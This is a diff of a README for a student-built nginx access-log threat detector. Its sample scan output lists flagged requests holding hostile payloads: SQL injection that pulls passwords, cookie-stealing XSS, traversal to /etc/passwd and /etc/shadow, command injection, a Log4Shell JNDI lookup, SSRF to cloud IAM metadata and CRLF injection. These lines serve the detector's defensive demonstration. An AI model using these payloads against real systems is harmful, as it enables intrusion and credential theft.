@@ -1,8 +1,23 @@
-# AI Web Threat Detection (from nginx logs)
+<div align="center">
 
-A real-time threat detection engine that reads nginx access logs and decides, request by request, whether the traffic is an attack. It combines **signature rules** (works on day 0) with an **ML ensemble** (autoencoder + random forest + isolation forest) that learns what normal traffic looks like.
+<img src=".github/banner.svg" width="100%" alt="AI Web Threat Detection: signature and behavioural detection over nginx access logs" />
+
+<img src="https://img.shields.io/badge/python-3.12+-0D1219?style=flat-square&logo=python&logoColor=00FF9C&labelColor=080B10" alt="Python 3.12+" />
+<img src="https://img.shields.io/badge/tests-192_passing-0D1219?style=flat-square&logo=pytest&logoColor=00FF9C&labelColor=080B10" alt="192 tests passing" />
+<img src="https://img.shields.io/badge/state-Redis-0D1219?style=flat-square&logo=redis&logoColor=00D9FF&labelColor=080B10" alt="Redis" />
+<img src="https://img.shields.io/badge/status-step_4_of_16-0D1219?style=flat-square&labelColor=080B10" alt="Status: step 4 of 16" />
+
+[Architecture](#architecture) · [Progress](#progress) · [Try it](#try-it) · [Design highlights](#design-highlights-so-far) · [Layout](#layout)
+
+</div>
+
+## Overview
+
+A real-time threat detection engine that reads nginx access logs and decides, request by request, whether the traffic is an attack. It combines **signature rules**, which work from day 0, with an **ML ensemble** (autoencoder, random forest and isolation forest) that will learn what normal traffic looks like.
 
 I'm building it **from scratch, step by step**, to learn how ML-based intrusion detection works end to end: log parsing, feature engineering, anomaly detection, async pipelines and real-time alerting.
+
+> **Status:** steps 0–4 are built and tested: parser, rule engine, per-request features, per-IP behaviour. The ML ensemble, API and dashboard below are **planned**, not implemented yet.
 
 ## Architecture
 
@@ -20,13 +35,13 @@ flowchart LR
     FUSE --> DB[("PostgreSQL")]
     FUSE --> PUB["Redis pub/sub"] --> WS["WebSocket"] --> UI["Dashboard"]
 
-    classDef done fill:#1f6f43,stroke:#2ea043,color:#fff
-    classDef wip fill:#7d5a00,stroke:#d29922,color:#fff
-    classDef todo fill:#30363d,stroke:#6e7681,color:#c9d1d9
+    classDef done fill:#0B2A1F,stroke:#00FF9C,color:#E6EDF3
+    classDef wip fill:#0B2230,stroke:#00D9FF,color:#E6EDF3
+    classDef todo fill:#161B22,stroke:#3A4350,color:#8B949E
     class LOG,PARSE,REQ,IPW,RULES done
     class ML,FUSE,DB,PUB,WS,UI todo
 ```
-<sub>🟩 built · ⬜ planned. Interactive map of the code: [GitDiagram](https://gitdiagram.com/Niranjan20061907/ai-threat-detection)</sub>
+<sub>Green border: built · grey: planned. Interactive map of the code: [GitDiagram](https://gitdiagram.com/Niranjan20061907/ai-threat-detection)</sub>
 
 ## Progress
 
@@ -55,16 +70,29 @@ python3 -m venv .venv
 .venv/bin/python -m app features ../data/sample-logs/sample-access.log --line 15
 ```
 
-Example output:
+Output of `scan` on the bundled sample log:
 
-```
-LINE  SEV    SCORE  RULES                             IP             REQUEST
-  11  HIGH    0.85  SQL_INJECTION                     192.0.2.77     GET /products?id=1'%20OR%201=1--
-  16  HIGH    0.95  COMMAND_INJECTION,PATH_TRAVERSAL  192.0.2.77     GET /tools/ping?host=127.0.0.1;cat%20/etc/passwd
-  17  HIGH    0.95  LOG4SHELL                         198.51.100.66  GET /
-  22  LOW     0.35  SCANNER_UA                        45.33.32.156   GET /.env
-  29  MEDIUM  0.60  BRUTE_FORCE                       192.0.2.140    POST /login
-  31  HIGH    0.90  LOGIN_AFTER_FAILURES,BRUTE_FORCE  192.0.2.140    POST /login
+```text
+LINE  SEV    SCORE  RULES                                              IP              REQUEST
+  11  HIGH    0.85  SQL_INJECTION                                      192.0.2.77      GET /products?id=1'%20OR%201=1--
+  12  HIGH    0.85  SQL_INJECTION                                      192.0.2.77      GET /products?id=-1%20UNION%20SELECT%20username,password%20FROM%20u...
+  13  HIGH    0.80  XSS                                                192.0.2.77      GET /search?q=%3Cscript%3Ealert(document.cookie)%3C/script%3E
+  14  MEDIUM  0.60  PATH_TRAVERSAL                                     192.0.2.77      GET /download?file=../../../../etc/passwd
+  15  HIGH    0.70  PATH_TRAVERSAL,DOUBLE_ENCODING,HIGH_ERROR_RATE     192.0.2.77      GET /download?file=%252e%252e%252f%252e%252e%252fetc%252fshadow
+  16  HIGH    0.95  COMMAND_INJECTION,PATH_TRAVERSAL                   192.0.2.77      GET /tools/ping?host=127.0.0.1;cat%20/etc/passwd
+  17  HIGH    0.95  LOG4SHELL                                          198.51.100.66   GET /
+  18  HIGH    0.95  LOG4SHELL                                          198.51.100.66   GET /?x=$%7Bjndi:ldap://198.51.100.66:1389/a%7D
+  19  HIGH    0.70  SSRF                                               192.0.2.77      GET /fetch?url=http://169.254.169.254/latest/meta-data/iam/security...
+  20  MEDIUM  0.65  CRLF_INJECTION                                     192.0.2.77      GET /redirect?url=/home%0d%0aSet-Cookie:%20session=attacker
+  21  MEDIUM  0.55  OPEN_REDIRECT                                      192.0.2.77      GET /redirect?next=//evil.example.net/login
+  22  LOW     0.35  SCANNER_UA                                         45.33.32.156    GET /.env
+  23  LOW     0.35  SCANNER_UA                                         45.33.32.156    GET /.git/config
+  24  LOW     0.35  SCANNER_UA                                         45.33.32.156    GET /wp-admin/
+  25  LOW     0.35  SCANNER_UA                                         45.33.32.156    GET /phpmyadmin/
+  26  LOW     0.40  SCANNER_UA,HIGH_ERROR_RATE                         45.33.32.156    GET /admin.php
+  29  MEDIUM  0.60  BRUTE_FORCE                                        192.0.2.140     POST /login
+  30  MEDIUM  0.60  BRUTE_FORCE                                        192.0.2.140     POST /login
+  31  HIGH    0.90  LOGIN_AFTER_FAILURES,BRUTE_FORCE,HIGH_ERROR_RATE   192.0.2.140     POST /login
 
 34 lines | 32 parsed | 2 malformed | flagged: HIGH 9, MEDIUM 5, LOW 5
 ```
@@ -106,3 +134,7 @@ backend/
   tests/
 data/sample-logs/                hand-labelled sample traffic
 ```
+
+---
+
+<div align="center"><sub><code>01 // SECURITY ENGINEERING</code> · part of <a href="https://github.com/Niranjan20061907">Niranjan K's portfolio</a></sub></div>
